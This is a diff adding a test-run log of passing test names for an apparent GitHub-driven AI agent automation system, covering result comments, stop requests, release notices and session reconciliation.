+src/entrypoints/machinery/read-run-ending.test.ts:
+(pass) endingFromSession > reads the ending the run that just finished recorded [0.13ms]
+(pass) endingFromSession > a session with no records has nothing to say [0.03ms]
+(pass) endingFromSession > nothing readable is nothing said [0.07ms]
+(pass) read-run-ending.ts > takes the core's word for it [33.60ms]
+(pass) read-run-ending.ts > publishes whether the run left a report, beside how it ended [20.73ms]
+(pass) read-run-ending.ts > tells the two ceilings apart [19.23ms]
+(pass) read-run-ending.ts > publishes whether the ending was one of the ceilings [66.97ms]
+(pass) read-run-ending.ts > a stop file present does not override what the run recorded [9.59ms]
+(pass) read-run-ending.ts > when the run wrote no session > the stop file is the fallback, and only then [19.13ms]
+(pass) read-run-ending.ts > when the run wrote no session > a clean exit is still a completed run [9.67ms]
+(pass) read-run-ending.ts > when the run wrote no session > it reports nothing rather than assuming a report [19.39ms]
+(pass) read-run-ending.ts > when the run wrote no session > it reports rather than failing [19.63ms]
+
+src/entrypoints/machinery/parse-pr-metadata.test.ts:
+(pass) parse-pr-metadata.ts > reads the issue the pull request belongs to, from the tag [8.87ms]
+(pass) parse-pr-metadata.ts > empty output when no metadata present [8.72ms]
+
+src/entrypoints/machinery/notify-new-release.test.ts:
+(pass) when a tree is up to date > nothing is written at all [36.05ms]
+(pass) when a tree is up to date > a notice left open after the upgrade is closed, and no new one is opened [42.34ms]
+(pass) when a tree is behind > one issue is opened, naming both versions [64.20ms]
+(pass) when a tree is behind > the notes carried are the ones between the two, and no others [64.02ms]
+(pass) when a tree is behind > an open notice is updated rather than a second one opened [64.09ms]
+(pass) when a tree is behind > an issue that is not a notice is left alone [65.35ms]
+(pass) when a tree is behind > a closed notice is not edited; a new one is opened instead [63.94ms]
+(pass) the plan inside the notice > a tree that differs from its release nowhere is told so, with the plan's counts [64.06ms]
+(pass) the plan inside the notice > a path this tree changed is named in the verdict, as what the overwrite replaces [63.24ms]
+(pass) the plan inside the notice > a file the adopter edited where upstream added nothing new is listed by the notice [62.23ms]
+(pass) the plan inside the notice > the base release failing to read degrades the plan but keeps the notice [61.67ms]
+(pass) a read that fails is not an answer > a latest release that could not be read fails the run and writes nothing [28.83ms]
+(pass) a read that fails is not an answer > a search that could not be made stops rather than opening a new issue [36.65ms]
+(pass) a read that fails is not an answer > a tree with no manifest fails, rather than reading as up to date [21.66ms]
+(pass) a read that fails is not an answer > unreadable notes and unreadable assets still leave a notice, saying what is missing [62.34ms]
+(pass) which releases are in the window > everything newer than the tree's own version [0.12ms]
+(pass) which releases are in the window > a version older than the page says so rather than claiming to be complete [0.03ms]
+(pass) which releases are in the window > the list is bounded, and what is left out is counted [0.19ms]
+(pass) when the repository asked for the update to be taken > an unset mode dispatches nothing, even with a token in the environment [64.82ms]
+(pass) when the repository asked for the update to be taken > `issue` behaves exactly as the unset default does [63.60ms]
+(pass) when the repository asked for the update to be taken > `pr` starts the update and writes no notice at all [41.57ms]
+(pass) when the repository asked for the update to be taken > no update token is a notice whose first line is the warning [62.31ms]
+(pass) when the repository asked for the update to be taken > a refused dispatch is a notice that points at the run log [76.28ms]
+(pass) when the repository asked for the update to be taken > an update pull request already open is neither dispatched nor announced [37.76ms]
+(pass) when the repository asked for the update to be taken > a closed update pull request is not dispatched again [54.92ms]
+(pass) when the repository asked for the update to be taken > the decline is reported once on the closed pull request, however often the cron runs [105.53ms]
+(pass) when the repository asked for the update to be taken > the decline is reported once on the open notice, however often the cron runs [113.34ms]
+(pass) when the repository asked for the update to be taken > the pull request it looks for is the one on this release's update branch [49.58ms]
+(pass) when update.detection_scope is marked > nothing marked is no notice, and the gate runs before the downloads [40.67ms]
+(pass) when update.detection_scope is marked > a marked release is announced, and the body says which one made it [82.98ms]
+(pass) when update.detection_scope is marked > a release that only mentions the token is not marked [39.87ms]
+(pass) when update.detection_scope is marked > `all` notices both windows, and says nothing about marks [138.65ms]
+(pass) when update.detection_scope is marked > a failed release read stops the run rather than reading as unmarked [39.72ms]
+(pass) when update.detection_scope is marked > an unmarked window takes nothing even in `pr` mode [39.40ms]
+(pass) markedReleases > only the marked ones newer than the tree's own version [0.16ms]
+(pass) markedReleases > a version the page does not reach keeps every mark the page carries [0.04ms]
+(pass) markedReleases > the token in the body is a mention, and a mention is no mark [0.02ms]
+
+src/entrypoints/machinery/save-agent-session.test.ts:
+(pass) save-agent-session.ts > a save that did not land is written on the node's thread, and the step stays green [27.56ms]
+(pass) save-agent-session.ts > a save that raises still writes the notice instead of dying on the stack trace [27.34ms]
+(pass) save-agent-session.ts > a notice that could not be posted turns the step red [19.93ms]
+(pass) save-agent-session.ts > a notice that never reads back turns the step red [1800.69ms]
+(pass) save-agent-session.ts > a run with no session to save says nothing on the thread [10.67ms]
+(pass) save-agent-session.ts > the notice names what was to be saved and what failed [0.32ms]
+
+src/entrypoints/machinery/release-verify-entry.test.ts:
+(pass) the verification entry a release appoints > the release's own field is the answer [0.45ms]
+(pass) the verification entry a release appoints > a field the tree wrote into its own manifest does not name the program [0.12ms]
+(pass) the verification entry a release appoints > a release published before the field existed is a refusal, not an empty path [0.09ms]
+(pass) the verification entry a release appoints > a program outside the roots the first stage compares is refused [0.08ms]
+(pass) the verification entry a release appoints > a program the release does not ship is refused [0.08ms]
+(pass) the verification entry a release appoints > a release that cannot be read is refused with the reader's reason [0.08ms]
+(pass) the verification entry a release appoints > a tree that cannot say which release it is has no program to ask for [0.10ms]
+(pass) the verification entry a release appoints > the release downloaded is the one the tree names [0.14ms]
+
+src/entrypoints/machinery/stop-on-close.test.ts:
+(pass) stop-on-close.ts > asks the run to stop, and says so where the run is looking [100.26ms]
+(pass) stop-on-close.ts > a bot's close reaches nothing, and reads nothing to find that out [13.89ms]
+(pass) stop-on-close.ts > closes the work under an issue even when nothing was running on it [144.03ms]
+(pass) stop-on-close.ts > names the work it actually closed, after closing it [138.57ms]
+(pass) stop-on-close.ts > a close GitHub refused is named as still open, not counted as closed [139.38ms]
+(pass) stop-on-close.ts > a thread nobody could read at the moment of the write says so, and still asks [93.96ms]
+(pass) stop-on-close.ts > nothing running and nothing open under it is nothing to do [39.58ms]
+(pass) stop-on-close.ts > a tree it could not read fails loudly rather than staying quiet [20.01ms]
+(pass) stop-on-close.ts > a running sub-issue is stopped and told why [168.92ms]
+(pass) stop-on-close.ts > a merged pull request under the issue is left alone [112.16ms]
+(pass) stop-on-close.ts > closing a parent whose only children are merged pull requests > says nothing about stopping runs, and does not ask anything to stop [51.29ms]
+(pass) stop-on-close.ts > closing a parent whose only children are merged pull requests > with an open sub-issue, the receipt is about the close and not about a run [179.86ms]
+(pass) stop-on-close.ts > an idle root and a running child: the receipt is the root's, the stop is the child's [188.63ms]
+(pass) stop-on-close.ts > a close that did not happen is named on the receipt, not only in the log [139.15ms]
+(pass) stop-on-close.ts > an open pull request under the issue is closed with it [115.03ms]
+(pass) stop-on-close.ts and the person who closed it > the closer's run will report to them, so the receipt is left off [96.28ms]
+(pass) stop-on-close.ts and the person who closed it > a failure under a suppressed receipt is news, so the receipt is posted after all [167.04ms]
+(pass) stop-on-close.ts and the person who closed it > somebody else closed it, so the receipt is what tells them [95.57ms]
+(pass) stop-on-close.ts and the person who closed it > with no run left to report, the closer still gets the receipt [138.73ms]
+(pass) stop-on-close.ts and the person who closed it > an idle root whose only run reports to the closer gets no comment [157.15ms]
+
+src/entrypoints/machinery/post-result-comment.test.ts:
+(pass) post-result-comment.ts buildCommentBody > mentions notify when there is no directive and the chain does not continue [1.14ms]
+(pass) post-result-comment.ts buildCommentBody > a turn waiting for checks writes `waiting`, and mentions nobody [0.13ms]
+(pass) post-result-comment.ts buildCommentBody > a reviewer that merged, or handed off, is not waiting for checks [0.15ms]
+(pass) post-result-comment.ts buildCommentBody > a closed node keeps the report, the ending and the footer, and mentions nobody [0.04ms]
+(pass) post-result-comment.ts buildCommentBody > work open under the node writes `waiting`, and a hand-off over it writes `handoff` [0.18ms]
+(pass) post-result-comment.ts buildCommentBody > a parent left with only unlaunched children ends, and mentions a person [0.09ms]
+(pass) post-result-comment.ts buildCommentBody > an open pull request under the node writes `waiting` too, with no child at all [0.10ms]
+(pass) post-result-comment.ts buildCommentBody > says so when a mention was defused, between the report and the footer [0.06ms]
+(pass) post-result-comment.ts buildCommentBody > names the call the loop guard stopped, without the log [0.35ms]
+(pass) post-result-comment.ts buildCommentBody > and says nothing about a loop when the run did not loop [0.03ms]
+(pass) post-result-comment.ts buildCommentBody > a loop ending with no verdict says nothing about the loop guard [0.06ms]
+(pass) post-result-comment.ts buildCommentBody > and says nothing when nothing was defused [0.03ms]
+(pass) post-result-comment.ts buildCommentBody > keeps the mention when a stop cancelled the directive's handoff [0.10ms]
+(pass) post-result-comment.ts buildCommentBody > and when a spent time budget cancelled it [0.05ms]
+(pass) post-result-comment.ts buildCommentBody > says outright when the run was cut short having said nothing [0.07ms]
+(pass) post-result-comment.ts buildCommentBody > does not tell someone who stopped a run that it completed [0.08ms]
+(pass) post-result-comment.ts buildCommentBody > nor that one which ran out of time completed [0.06ms]
+(pass) post-result-comment.ts buildCommentBody > stops advising a resume when the pull request merged [0.09ms]
+(pass) post-result-comment.ts buildCommentBody > points at the thread even when it has no number [0.05ms]
+(pass) post-result-comment.ts buildCommentBody > names the reopen when the thread was closed without merging [0.04ms]
+(pass) post-result-comment.ts buildCommentBody > keeps the resume when the state could not be read [0.04ms]
+(pass) post-result-comment.ts buildCommentBody > a run that finished still says so [0.05ms]
+(pass) post-result-comment.ts buildCommentBody > a run that ended without writing a report is not told it completed [0.03ms]
+(pass) post-result-comment.ts buildCommentBody > a run that said nothing is not tagged as one to resume [0.03ms]
+(pass) post-result-comment.ts buildCommentBody > omits the mention when a directive is present [0.08ms]
+(pass) post-result-comment.ts buildCommentBody > omits the mention when the chain already continues [0.12ms]
+(pass) post-result-comment.ts buildCommentBody > tags a directive handoff as one, on the node it hands over [0.10ms]
+(pass) post-result-comment.ts buildCommentBody > omits the mention when a closed sub-issue hands back to its parent [0.07ms]
+(pass) post-result-comment.ts buildCommentBody > keeps it when the closed sub-issue's run left nothing to hand back [0.07ms]
+(pass) post-result-comment.ts buildCommentBody > keeps the mention when a sub-issue run ends with the sub-issue open [0.08ms]
+(pass) post-result-comment.ts buildCommentBody > appends the ran-out warning [0.09ms]
+(pass) post-result-comment.ts buildCommentBody > a stop says the session is saved and how to continue [0.12ms]
+(pass) post-result-comment.ts buildCommentBody > the ceiling a run hit is named, and this runner only ever hits the clock [0.09ms]
+(pass) post-result-comment.ts buildCommentBody > an iteration ceiling, which a project can still set, is named as one [0.06ms]
+(pass) post-result-comment.ts buildCommentBody > a run cut off for repeating itself says so, not that it ran out of time [0.08ms]
+(pass) post-result-comment.ts buildCommentBody > a run cut off by its context window says so, not that it ran out of time [0.06ms]
+(pass) post-result-comment.ts buildCommentBody > what the tools did to the run reads as the machine's, under the run link [0.08ms]
+(pass) post-result-comment.ts buildCommentBody > and is absent when the tools gave the run no trouble [0.04ms]
+(pass) post-result-comment.ts buildCommentBody > strips a marker the run's report quotes, and leaves a fenced sample [0.05ms]
+(pass) post-result-comment.ts buildCommentBody > a stopped run on a node whose parent is parked says so [0.14ms]
+(pass) post-result-comment.ts buildCommentBody > an ordinary ending, or a parent that is not waiting, keeps the sentence out [0.09ms]
+(pass) post-result-comment.ts main > refuses to run without --output rather than guessing a path [18.89ms]
+(pass) post-result-comment.ts main > names the repeated call from the session's verdict on a failed run [96.95ms]
+(pass) post-result-comment.ts main > says nothing about the loop guard when the session carries no verdict [96.63ms]
+(pass) post-result-comment.ts main > posts for a stopped run that said nothing, rather than skipping with it [98.32ms]
+(pass) post-result-comment.ts main > posts a no-report notice when the output file is missing [89.96ms]
+(pass) post-result-comment.ts main > posts a no-report notice when atomaton_output.txt is blank [92.14ms]
+(pass) post-result-comment.ts main > posts a no-report notice for a completed run whose last turn made no tool calls [91.42ms]
+(pass) post-result-comment.ts main > posts a no-report notice when the session is missing [96.11ms]
+(pass) post-result-comment.ts main > posts a no-report notice when the session is not readable JSON [102.75ms]
+(pass) post-result-comment.ts main > posts for a session whose last turn made tool calls, when no tool recorded an ending [197.44ms]
+(pass) post-result-comment.ts main > appends the footer onto the tool's recorded ending comment [34.20ms]
+(pass) post-result-comment.ts main > publishes the recorded ending comment as comment_id [32.65ms]
+(pass) post-result-comment.ts main > posts when the last turn's tool_calls is an empty array [90.83ms]
+(pass) post-result-comment.ts main > posts when the session holds no assistant message [89.52ms]
+(pass) post-result-comment.ts main > posts normally when atomaton_output.txt has real content [77.06ms]
+(pass) post-result-comment.ts main > counts what the tools did to this run, out of the session it was handed [77.33ms]
+(pass) post-result-comment.ts main > reads the issue's own state to decide the mention, and only for an issue run [89.50ms]
+(pass) post-result-comment.ts main > a failed run on a parked parent's child names the parent [108.23ms]
+(pass) post-result-comment.ts main > does not look the number up as an issue on a pull request run [84.52ms]
+(pass) salvaging a run that ended before it reported > the last thing the agent said, not the last message [0.27ms]
+(pass) salvaging a run that ended before it reported > an earlier run's conclusion is not this run's fragment [0.08ms]
+(pass) salvaging a run that ended before it reported > no boundary salvages nothing [0.04ms]
+(pass) salvaging a run that ended before it reported > nothing to salvage is a real answer [0.04ms]
+(pass) salvaging a run that ended before it reported > a missing or unreadable session salvages nothing rather than failing [0.07ms]
+(pass) salvaging a run that ended before it reported > the comment says it is not a report [0.25ms]
+(pass) salvaging a run that ended before it reported > an ordinary report carries no such warning [0.04ms]
+(pass) the no-report notice for a run whose silence is its own > says the run said nothing, without the cut-short machinery around it [0.08ms]
+(pass) a failed run that said nothing > posts the failure notice, tagged as the ending the watch looks for [0.10ms]
+(pass) a failed run that said nothing > carries the log's own line saying why, below what to do about it [0.07ms]
+(pass) a failed run that said nothing > posts without an excerpt when the log gave up nothing [0.05ms]
+(pass) a failed run that said nothing > says what became of the run, that its session survived, and both ways forward [0.04ms]
+(pass) a failed run that said nothing > says it did not finish rather than that it ended quietly [0.03ms]
+(pass) post-result-comment.ts for a failed run with nothing to show > posts, rather than skipping on a session that happens to end in tool calls [94.73ms]
+(pass) post-result-comment.ts for a failed run with nothing to show > labels whatever text it left as a fragment rather than a report [94.84ms]
+(pass) post-result-comment.ts for a failed run with nothing to show > appends onto the tool's ending comment when one was recorded, even for a failed run [32.41ms]
+(pass) the metrics link in the footer > it points at the report on atomaton-data, and is the run line's only link [0.22ms]
+(pass) the metrics link in the footer > an unknown repository means no link rather than a guessed one [0.04ms]
+(pass) the metrics link in the footer > one block, below the mention, carrying the token line with it [0.05ms]
+(pass) the dashboard link the footer no longer carries > the run line has it nowhere, metrics being its only link [0.04ms]
+(pass) the run that reached a limit > the tool tally is in the footer, under the line saying what to do [0.09ms]
+(pass) the run that reached a limit > the tally is absent on a run that did not reach a limit [0.03ms]
+(pass) the run that reached a limit > says which runs named the person [0.13ms]
+(pass) buildFooter > assembles every piece the run knows, in one block [0.04ms]
+(pass) buildFooter > an absent piece is an absent line, not a guess at it [0.05ms]
+(pass) a closing message that was not a call > says the message made no one clear call, and makes the machinery's own call [0.06ms]
+(pass) a closing message that was not a call > an unreadable call alone still reaches a person, and is not a hand-off [0.36ms]
+(pass) a closing message that was not a call > stays quiet when the agent called the person itself [0.05ms]
+(pass) a closing message that was not a call > speaks when the agent called nobody [0.03ms]
+(pass) post-result-comment.ts on a closing message > the owner it was told to call is neither escaped nor asked again [89.02ms]
+(pass) post-result-comment.ts on a closing message > a refused message keeps its text, makes no calls, and says so [89.74ms]
+(pass) post-result-comment.ts on a closing message > a refused message escapes even the owner it would have been allowed to call [90.40ms]
+(pass) post-result-comment.ts on a run that reached its limit > writes notified=true and carries the tally when the comment mentioned the person [84.73ms]
+(pass) post-result-comment.ts on a run that reached its limit > writes notified=false when nobody was configured to mention [85.74ms]
+(pass) the log excerpt a failure notice carries > keeps only the lines that might say what went wrong [0.23ms]
+(pass) the log excerpt a failure notice carries > stops at five, because a comment is not a log viewer [0.07ms]
+(pass) the log excerpt a failure notice carries > keeps the end of the matching set, where the reason is [0.02ms]
+(pass) the log excerpt a failure notice carries > a warning counts as something that might say what went wrong [0.02ms]
+(pass) the log excerpt a failure notice carries > credential-shaped text does not survive into the comment [0.03ms]
+(pass) the log excerpt a failure notice carries > a log with nothing interesting yields nothing [0.01ms]
+(pass) the log excerpt a failure notice carries > a coloured log line loses its terminal formatting [0.04ms]
+(pass) the log excerpt a failure notice carries > other terminal controls do not survive either [0.03ms]
+(pass) post-result-comment.ts on a hard crash > posts exactly one comment, and it is the did-not-finish notice [96.53ms]
+(pass) post-result-comment.ts on a hard crash > leaves the run green when the failure was atoma's own and the notice landed [96.38ms]
+(pass) post-result-comment.ts on a hard crash > leaves the run red when the failure was the machinery's, having still healed the thread [94.48ms]
+(pass) post-result-comment.ts on a hard crash > labels whatever text the crashed run left as a fragment [96.12ms]
+(pass) post-result-comment.ts on a hard crash > posts for a crash on a run that claimed no ask, with the ids reading 0 [77.96ms]
+(pass) post-result-comment.ts on a hard crash > posts rather than appending to an ending comment the run recorded [94.80ms]
+(pass) post-result-comment.ts on a hard crash > says nothing about a failure when the step came back [90.11ms]
+(pass) post-result-comment.ts on a hard crash > exits non-zero when the comment itself cannot be posted [89.99ms]
+(pass) post-result-comment.ts on a hard crash > a coloured failure log posts, with an excerpt that carries no escapes [97.57ms]
+(pass) post-result-comment.ts on a hard crash > exits non-zero when the posted comment does not read back as written [3620.92ms]
+(pass) post-result-comment.ts on a hard crash > writes `waiting` when work is open under the node, read off the thread [109.49ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > a person's handover posts when nothing newer stands on the thread [90.92ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the node's state is read again at the judgment, not taken from the facts read [90.19ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > a newer dispatch on the thread stands the person's handover down, and nothing posts [77.07ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > a closed node posts the report and its ending, and mentions nobody [89.15ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the dispatch marker that started the run does not stand its own ending down [96.82ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > konban PR #119's thread (#1270) > the run's own dispatch marker does not stand its ending down [0.55ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > konban PR #119's thread (#1270) > an anchor with no run id stands down on the same thread, and says which claim [0.03ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the push's own hold (#1316) > the run's own hold does not stand its result comment down [0.02ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the push's own hold (#1316) > and neither does it with the ask alone as the anchor's word [0.16ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > a newer claim beside the ask stands the person's handover down [83.63ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > a hold the machinery armed after the ask stands the person's handover down [77.43ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > a thread nobody could read mentions nobody, and holds the turn [59.64ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the park posts when the checks are still running and only the run's own hold is newer [112.76ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the park stands down when the checks have their conclusion — the verdict owns the hand-off [105.91ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the park stays silent when a resumed run armed a hold of its own [113.42ms]
+(pass) post-result-comment.ts and the handover judgment (#998) > the park stands down when something newer than the run's own hold took the turn [108.33ms]
+
+src/entrypoints/machinery/inject-loop-continuation.test.ts:
+(pass) inject-loop-continuation.ts > appends the note for the recorded verdict as one user turn [12.74ms]
+(pass) inject-loop-continuation.ts > a session carrying no verdict is left alone [8.84ms]
+(pass) inject-loop-continuation.ts > a missing session file is reported and tolerated [8.34ms]
+(pass) inject-loop-continuation.ts > refuses to guess when given no session path [7.48ms]
+
+src/entrypoints/machinery/inject-uncommitted-notice.test.ts:
+(pass) inject-uncommitted-notice.ts > appends a commit-and-push notice to the given session file [7.82ms]
+(pass) inject-uncommitted-notice.ts > a missing session file is reported and tolerated [8.16ms]
+(pass) inject-uncommitted-notice.ts > refuses to guess when given no session path [7.95ms]
+
+src/entrypoints/machinery/request-stop.test.ts:
+(pass) request-stop.ts > carries the tag the running job polls for [0.14ms]
+(pass) request-stop.ts > a receipt that quotes the removed comment is a quotation, and one that quotes nothing is not [0.22ms]
+(pass) request-stop.ts > is excluded from the agent's context [0.01ms]
+(pass) request-stop.ts > names whose comment it was, and notifies nobody [0.02ms]
+(pass) request-stop.ts > does not say the comment was removed before it has been [0.03ms]
+(pass) request-stop.ts > says the stop is not immediate, and that the run will report [0.02ms]
+(pass) request-stop.ts > names the work under this issue that the stop also reached [0.02ms]
+(pass) request-stop.ts > says nothing about other work when the stop reached none
+(pass) stopRequestedNotice on a comment that also carried commands > names what it carried, and says it did not run [0.03ms]
+(pass) stopRequestedNotice on a comment that also carried commands > is a stop the running job acts on [0.09ms]
+(pass) stopRequestedNotice on a comment that also carried commands > keeps the words, tagged as a quotation [0.05ms]
+(pass) stopRequestedNotice on a comment that also carried commands > quotes the comment the receipt is about to replace [0.02ms]
+(pass) stopRequestedNotice on a comment that also carried commands > says each one, for more than two commands [0.02ms]
+(pass) commandsAfterStop > is empty for a comment that only stops [0.07ms]
+(pass) commandsAfterStop > names the rest in the order they were written [0.07ms]
+(pass) commandsAfterStop > shows a malformed line as it was written [0.02ms]
+(pass) commandsAfterStop > does not count a command quoted inside prose [0.03ms]
+(pass) commandsAfterStop > does not name a command quoted inside a fence [0.03ms]
+(pass) parkExit > a park ends: the ending closes the claim the waiting ending held open [0.03ms]
+(pass) parkExit > a live run's claim is never ended by a stop receipt
+(pass) parkExit > a re-invoked parent working on the parked ask is not ended either
+(pass) parkExit > no claim, no exit
+(pass) parkEndedNotice > carries the ending that closes the parked claim [0.04ms]
+(pass) parkEndedNotice > names no command when the thread names no agent [0.02ms]
+(pass) parkEndedNotice > is not a quotation, so the readers see the ending [0.01ms]
+(pass) strandedAskExit > an ask nothing took, with no run coming and the window passed, is settled [0.08ms]
+(pass) strandedAskExit > a run for the node holds the stop, however old the ask is [0.01ms]
+(pass) strandedAskExit > inside the dispatch window nothing is settled [0.01ms]
+(pass) strandedAskExit > a claim on it is not a wait to end
+(pass) strandedAskExit > an ending answering it is not a wait to end
+(pass) strandedAskExit > a settlement naming it is not a wait to end
+(pass) strandedAskExit > a run listing nobody could read settles nothing [0.01ms]
+(pass) strandedAskExit > an ask whose time cannot be read settles nothing
+(pass) strandedAskExit > a node with no ask on it is nothing to settle
+(pass) strandedAskNotice > carries the record that says the handover never completed [0.13ms]
+(pass) strandedAskNotice > is not written in the turn's vocabulary [0.07ms]
+(pass) strandedAskNotice > is for the person, and nobody else's words [0.03ms]
+(pass) strandedAskNotice > leaves the thread a person's turn, as `wrapped-up` and not as a returned ending [0.09ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > settles the wait as a handover that never completed, and gives the node back [192.01ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > the stop's own run is not the run that is coming [185.93ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a queued run is the one to wait for, so nothing is settled [121.00ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a run that took the ask is the one to wait for, so nothing is settled [137.08ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a run listing nobody could read settles nothing [110.77ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > inside the dispatch window nothing is settled [127.17ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a park whose ending could not be posted keeps the node, and fails the step [87.74ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a parked node ends through the park's own exit, and only that [143.61ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a parked node whose thread names no agent gets the wording that names no command [143.42ms]
+(pass) request-stop.ts and a park a resumed run took back up (#1210) > the stop reaches the run that holds the node, and writes no ending of its own [130.09ms]
+(pass) request-stop.ts and a park a resumed run took back up (#1210) > a node held for its checks is still ended by the stop [143.61ms]
+(pass) request-stop.ts and the handover judgment (#998) > the stranded-ask handback posts and moves the labels when nothing newer took the turn [184.80ms]
+(pass) request-stop.ts and the handover judgment (#998) > a run that claimed the ask in the window stands the stranded handback down [134.28ms]
+(pass) request-stop.ts and the handover judgment (#998) > a newer dispatch on the thread stands the stranded handback down [130.12ms]
+(pass) request-stop.ts and the handover judgment (#998) > an unreadable thread stands the stranded handback down [129.01ms]
+(pass) request-stop.ts and the handover judgment (#998) > the park ends even with a newer turn parked on the thread [129.73ms]
+(pass) request-stop.ts and the person who typed it > the person the run will report to is sent the stop request without the receipt [102.71ms]
+(pass) request-stop.ts and the person who typed it > anybody else still gets the receipt [102.65ms]
+(pass) request-stop.ts and the person who typed it > a stop that also carried commands still says what became of them [101.98ms]
+(pass) request-stop.ts, the receipt, and the delete > the receipt is posted, read back, and only then is the comment removed [101.96ms]
+(pass) request-stop.ts, the receipt, and the delete > a receipt that did not land leaves the comment where it is, and fails the step [93.99ms]
+(pass) request-stop.ts, the receipt, and the delete > a receipt that did not read back as written is not taken as landed [3627.66ms]
+(pass) request-stop.ts, the receipt, and the delete > a removal that failed is corrected on the thread [109.12ms]
+
+src/entrypoints/machinery/reconcile-github-session.test.ts:
+(pass) reconcile-github-session.ts > persists stable GitHub context before history and appends only new events [0.63ms]
+(pass) reconcile-github-session.ts > updates existing GitHub events in place without duplicating them [0.08ms]
+(pass) reconcile-github-session.ts > keeps a coherent timeline across repeated turns, edits, and deletions [0.26ms]
+(pass) reconcile-github-session.ts > preserves tool history and appends every comment observed before slash-command dispatch [0.14ms]
+(pass) reconcile-github-session.ts > an event that disappeared from a COMPLETE read is tombstoned, not dropped [0.07ms]
+(pass) reconcile-github-session.ts > an event missing from a read that did not complete is not tombstoned [0.11ms]
+(pass) reconcile-github-session.ts > stores the processed snapshot even when no result comment is posted [0.05ms]
+(pass) reconcile-github-session.ts > removing a GitHub event preserves assistant-tool adjacency [0.06ms]
+  Skipping current agent comment from shared context: id=101
+(pass) reconcile-github-session.ts > filters out only the current agent's own result comments [0.12ms]
+(pass) reconcile-github-session.ts > reuses the snapshot hash to skip unchanged context [0.05ms]
+(pass) reconcile-github-session.ts > a human comment containing an agent marker is not filtered [0.07ms]
+  Skipping operational notification from LLM context: id=302
+(pass) reconcile-github-session.ts > excludes marked operational notices but keeps human-action notifications [0.17ms]
+(pass) reconcile-github-session.ts > every event type reaches the agent, there being no policy that could drop one [0.10ms]
+(pass) the events file's completeness decides what the session records as deleted > a read that did not complete leaves the comment alone [25.51ms]
+(pass) the events file's completeness decides what the session records as deleted > a complete read that no longer holds the comment records the deletion [12.21ms]
+
+src/entrypoints/machinery/decide-reask.test.ts:
+(pass) decide-reask.ts > a failed first turn is never asked [32.98ms]
+(pass) decide-reask.ts > a closing message no reader could start is asked to be written again [42.60ms]
+(pass) decide-reask.ts > and with no time left its calls are refused without a second turn [32.48ms]
+(pass) decide-reask.ts > and nor is a run the person stopped [32.63ms]
+(pass) decide-reask.ts > a breaking ending with no time left refuses its calls without a second turn [33.03ms]
+(pass) decide-reask.ts > a breaking ending is rejected in the session, and a second turn is asked for [42.50ms]
+(pass) decide-reask.ts > a run that stopped on a sentence is not asked any more [35.55ms]
+(pass) decide-reask.ts > a run the loop guard stopped is asked for one more turn [41.11ms]
+(pass) decide-reask.ts > a loop abort with no time left keeps the first turn's ending [31.53ms]
+(pass) decide-reask.ts > a loop ending with no verdict is treated as it is today [32.59ms]
+(pass) decide-reask.ts > a caller that leaves an argument out is refused, not defaulted [18.60ms]
+(pass) decide-reask.ts > the thread decides whether this run may be asked at all > a thread nobody can read asks nothing [31.98ms]
+(pass) decide-reask.ts > the thread decides whether this run may be asked at all > a claim another run took asks nothing [32.34ms]
+(pass) decide-reask.ts > the thread decides whether this run may be asked at all > a closed node asks nothing [33.72ms]
+
+src/entrypoints/machinery/decide-turn-ending.test.ts:
+(pass) decide-turn-ending.ts > the run's own account > a failed outcome is `failed`, whatever the thread says [67.24ms]
+(pass) decide-turn-ending.ts > the run's own account > a run that said nothing is published as such [62.92ms]
+(pass) decide-turn-ending.ts > the run's own account > and a run that did leave a report is finished [61.00ms]
+(pass) decide-turn-ending.ts > the run's own account > a stopped run is `stopped`, even with a run on its way [61.09ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > this run's own `atomaton:next` is what dispatches [61.00ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > a hand-off another run wrote is not this run's dispatch [61.11ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > an ending that named nobody dispatches nobody [60.57ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > a name that no longer resolves to an agent is not a hand-off [60.62ms]
+(pass) decide-turn-ending.ts > who runs next, read off the ending comment > the chain's limit publishes who would have run, and dispatches nobody [60.35ms]
+(pass) decide-turn-ending.ts > the dispatch still on its way, off the thread > an unclaimed ask and a live run hold the node, and hand nobody anything [61.33ms]
+(pass) decide-turn-ending.ts > the dispatch still on its way, off the thread > a listing that could not be read does not change the ending [43.81ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > work open under the node keeps the guard [96.35ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > an open child nobody started does not park the node [77.73ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > a tree nobody could read parks, and holds the node [59.25ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > no children open is not a park [60.15ms]
+(pass) decide-turn-ending.ts > the park, read off the issue tree > a hand-off outranks the park, and the node stays held [83.27ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > a required check still running is the wait, and asks for the arm [100.81ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > checks that landed are not a wait [99.19ms]
+(pass) decide-turn-ending.ts > the checks a pull request still owes > a failing required check is a judgement, not a wait [96.98ms]
